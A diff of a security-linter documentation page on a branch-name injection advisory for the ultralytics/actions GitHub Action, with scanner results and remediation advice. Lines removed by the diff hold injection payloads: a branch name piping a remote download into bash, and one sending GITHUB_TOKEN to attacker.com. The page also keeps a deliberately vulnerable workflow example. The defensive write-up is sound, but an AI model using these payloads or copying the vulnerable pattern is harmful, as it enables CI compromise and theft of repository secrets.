@@ -1,48 +1,37 @@
 ---
-title: "GHSA-7x29-qqmq-v6qc"
+title: "Ultralytics Actions: privileged branch injection"
 weight: 12
 ---
 
-# GHSA-7x29-qqmq-v6qc
+# GHSA-7x29-qqmq-v6qc: Ultralytics Actions: privileged branch injection
 
-## Summary
+## Advisory
 
-| Field | Value |
-|-------|-------|
-| CVE | Not assigned |
-| Affected Action | ultralytics/actions |
-| Severity | High (CVSS 7.8) |
-| Vulnerability Type | Script Injection (CWE-94) |
-| Published | 2025-01-29 |
+The Ultralytics composite action interpolated pull request branch names into run steps. A crafted branch name could execute commands when a caller ran the action in a privileged pull_request_target context.
 
-## Vulnerability Description
+The [GitHub Advisory Database record](https://github.com/advisories/GHSA-7x29-qqmq-v6qc) is the source for the affected versions and publication date below. Advisory severity is separate from sisakulint finding severity.
 
-The ultralytics/actions GitHub Action (versions <= 0.0.2) is vulnerable to script injection through the `github.head_ref` and `github.event.pull_request.head.ref` context variables when used with `pull_request_target` workflows. This is particularly severe because it executes in a privileged context with write permissions and access to secrets.
+| Field | Advisory record |
+|---|---|
+| CVE | Not assigned in the record |
+| Advisory severity | high |
+| Database publication | 2024-08-14 |
 
-**Technical Details:**
-- CVSS Score: 7.8/10 (CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:N/SC:L/SI:H/SA:N)
-- CWE-94: Improper Control of Generation of Code (Code Injection)
-- The vulnerability exists in the composite action's `action.yml` where GitHub context expressions are used directly in `run` steps
+| Package | Affected versions | First patched version in this range |
+|---|---|---|
+| `ultralytics/actions` | `<= 0.0.2` | `0.0.3` |
 
-**Proof of Concept:**
-1. Fork a repository using ultralytics/actions in a `pull_request_target` workflow
-2. Create a branch with injection payload: `Hacked";{curl,-sSfL,<malicious-url>}${IFS}|${IFS}bash`
-3. Create a draft pull request
-4. If the action is reachable, achieve arbitrary code execution
+## How the vulnerability works
 
-**Attack Impact:**
-- Execute arbitrary code in the base branch context
-- Abuse `GITHUB_TOKEN` permissions for unauthorized actions
-- Steal workflow secrets
-- Compromise repository integrity
+The calling workflow may contain only a `uses` step while the vulnerable shell program lives inside the composite action. A `pull_request_target` caller can therefore bring contributor-controlled branch text into code that runs with the base repository's privileges without visibly interpolating that text in its own `run` blocks.
 
-**The Fix (v0.0.3):**
-The security patch moves GitHub context variables to environment variables:
-- Before: `echo "github.head_ref: ${{ github.head_ref }}"`
-- After: Uses `env: HEAD_REF: ${{ github.head_ref }}` then `echo "github.head_ref: $HEAD_REF"`
+Inspect both the call site and the selected action revision. Updating the action removes its known interpolation defect; reviewing the caller determines which inputs and credentials it supplies. Offline analysis of the caller alone cannot substitute for reading a remote action definition, and a pinned vulnerable revision remains vulnerable.
 
-## Vulnerable Pattern
+## Documentation example
 
+This simplified example is retained from the site’s earlier case study. It is not a complete checkout of the affected project or an exact copy of the advisory’s proof of concept. The result below applies only to this YAML.
+
+<!-- sisakulint-case-example:start -->
 ```yaml
 on:
   pull_request_target:
@@ -67,80 +56,43 @@ jobs:
           # Also vulnerable in GITHUB_STEP_SUMMARY
           echo "## PR from branch ${{ github.head_ref }}" >> $GITHUB_STEP_SUMMARY
 ```
+<!-- sisakulint-case-example:end -->
 
-**Attack Vector**: An attacker can create a branch with name:
-- `test$(curl http://attacker.com/?token=$GITHUB_TOKEN)`
-- `feature$(printenv >> $GITHUB_STEP_SUMMARY)`
-- These commands execute with write permissions and secret access
+## Reproduced result with v0.4.2
 
-## sisakulint Detection Result
+This is an offline scan of the single example above, saved as `.github/workflows/example.yml` in an otherwise empty directory. No repository facts, external action files, acceptance file or network access were supplied.
 
-```
-script/actions/advisory/GHSA-7x29-qqmq-v6qc-vulnerable.yaml:26:16: checking out untrusted code from pull request in workflow with privileged trigger 'pull_request_target' (line 12). This allows potentially malicious code from external contributors to execute with access to repository secrets. Use 'pull_request' trigger instead, or avoid checking out PR code when using 'pull_request_target'. See https://gh-intel.github.io/lint/docs/rules/untrustedcheckout/ for more details [untrusted-checkout]
-script/actions/advisory/GHSA-7x29-qqmq-v6qc-vulnerable.yaml:31:39: code injection (critical): "github.head_ref" is potentially untrusted and used in a workflow with privileged triggers. Avoid using it directly in inline scripts. Instead, pass it through an environment variable. See https://gh-intel.github.io/lint/docs/rules/codeinjectioncritical/ [code-injection-critical]
-script/actions/advisory/GHSA-7x29-qqmq-v6qc-vulnerable.yaml:32:20: code injection (critical): "github.head_ref" is potentially untrusted and used in a workflow with privileged triggers. Avoid using it directly in inline scripts. Instead, pass it through an environment variable. See https://gh-intel.github.io/lint/docs/rules/codeinjectioncritical/ [code-injection-critical]
-script/actions/advisory/GHSA-7x29-qqmq-v6qc-vulnerable.yaml:38:38: code injection (critical): "github.head_ref" is potentially untrusted and used in a workflow with privileged triggers. Avoid using it directly in inline scripts. Instead, pass it through an environment variable. See https://gh-intel.github.io/lint/docs/rules/codeinjectioncritical/ [code-injection-critical]
-script/actions/advisory/GHSA-7x29-qqmq-v6qc-vulnerable.yaml:45:42: code injection (critical): "github.head_ref" is potentially untrusted and used in a workflow with privileged triggers. Avoid using it directly in inline scripts. Instead, pass it through an environment variable. See https://gh-intel.github.io/lint/docs/rules/codeinjectioncritical/ [code-injection-critical]
-script/actions/advisory/GHSA-7x29-qqmq-v6qc-vulnerable.yaml:45:42: argument injection (critical): "github.head_ref" is potentially untrusted and used as command-line argument to 'gh' in a workflow with privileged triggers. Attackers can inject malicious options (e.g., --output=/etc/passwd). Use '--' to end option parsing or pass through environment variables. See https://docs.github.com/en/actions/security-guides/security-hardening-for-github-actions [argument-injection-critical]
+```sh
+sisakulint --root example-root --format json
 ```
 
-### Analysis
+| Reported kind | Certainty | Severity | Locations |
+|---|---|---|---|
+| [code-injection]({{< ref "docs/rules/code-injection.md" >}}) · `controlled` | conditional | critical | 17:21, 22:39, 16:40 |
+| [dangerous-triggers]({{< ref "docs/rules/dangerous-triggers.md" >}}) · `token-write` | conditional | high | 7:5 |
 
-| Detected | Rule | Category Match |
-|----------|------|----------------|
-| Yes | CodeInjectionCriticalRule | Yes - Perfect match |
-| Yes | ArgumentInjectionCriticalRule | Yes |
-| Yes | UntrustedCheckoutRule | Yes |
+Exit code: **2**. Locations are `line:column` in the displayed example. `conditional` requires an unanswered fact; `inconclusive` means the scanner did not establish whether the reported location has the vulnerability. Neither means a confirmed exploit.
 
-**Detection Details:**
-- `CodeInjectionCriticalRule` **detects all 4 instances** of vulnerable `github.head_ref` usage (lines 31, 32, 38, 45)
-- `ArgumentInjectionCriticalRule` detects command-line argument injection in `gh` command (line 45)
-- `UntrustedCheckoutRule` detects unsafe checkout in privileged context (line 26)
-- Provides correct remediation: "pass it through an environment variable"
-- Auto-fix available: Moves expressions to environment variables and adds `--` marker for argument injection
+The conditional results depend on these unanswered facts (JSON conditions from the report):
 
-## Mitigation
+- `{"eq":true,"query":{"input_path":".github/workflows/example.yml","kind":"repo.pull-request-target-allowed"}}`
 
-1. **Use environment variables**: This is the primary mitigation
-   ```yaml
-   env:
-     BRANCH_NAME: ${{ github.head_ref }}
-   run: |
-     echo "Processing branch: $BRANCH_NAME"
-     echo "$BRANCH_NAME" > branch.txt
-   ```
+## Relationship to the advisory
 
-2. **Reduce permissions**: Use minimal required permissions
-   ```yaml
-   permissions:
-     contents: read
-     pull-requests: read
-   ```
+The affected implementation is inside an action or reusable workflow. An offline scan of a caller does not read that external implementation. [code-injection]({{< ref "docs/rules/code-injection.md" >}}) may identify related visible patterns, but generic trigger, permission and tag findings are not detection of this advisory’s underlying defect.
 
-3. **Avoid pull_request_target**: Use pull_request trigger when possible
-   ```yaml
-   on:
-     pull_request:
-       types: [opened, synchronize]
-   ```
+The [known-vulnerable-actions]({{< ref "docs/rules/known-vulnerable-actions.md" >}}) rule is fact-dependent and is skipped by this default offline run. Use action/advisory facts or an online scan to evaluate version matches. A database match and a demonstrated exploit are different conclusions.
 
-4. **Add input validation**: Validate branch name format
-   ```yaml
-   env:
-     BRANCH_NAME: ${{ github.head_ref }}
-   run: |
-     if [[ "$BRANCH_NAME" =~ ^[a-zA-Z0-9/_-]+$ ]]; then
-       echo "Valid branch name"
-     else
-       echo "Invalid branch name"
-       exit 1
-     fi
-   ```
+## Remediation
 
-## References
+Use a patched release of the affected package listed above, then review the actual workflow and action inputs. Where attacker text is needed as data, pass it through an appropriate data interface rather than inserting it into shell or JavaScript source. Review the action’s implementation as well as the caller.
 
-- [GitHub Advisory](https://github.com/advisories/GHSA-7x29-qqmq-v6qc)
-- [Repository Security Advisory](https://github.com/ultralytics/actions/security/advisories/GHSA-7x29-qqmq-v6qc)
-- [Security Patch Commit](https://github.com/ultralytics/actions/commit/8069e0ac4c23170f308ea6985783e64ca4a7900a)
-- [ultralytics/actions Repository](https://github.com/ultralytics/actions)
-- [sisakulint: Code Injection Critical Rule]({{< ref "../rules/codeinjectioncritical.md" >}})
+A rule appearing in a result does not imply an automatic fix is available. Consult the current rule page for its fix kinds and review requirements.
+
+## Sources and reproducibility
+
+- [Primary advisory](https://github.com/advisories/GHSA-7x29-qqmq-v6qc)
+- [v0.4.2 README](https://github.com/gh-intel/sisakulint/blob/v0.4.2/README.md) and [migration guide](https://github.com/gh-intel/sisakulint/blob/v0.4.2/MIGRATION.md)
+- [Released code-injection implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/codeinjection.go)
+- [Released known-vulnerable-actions implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/knownvulnerableactions.go)
+- [Case-example methodology]({{< ref "docs/advisory/_index.md" >}}#reproducing-the-examples)
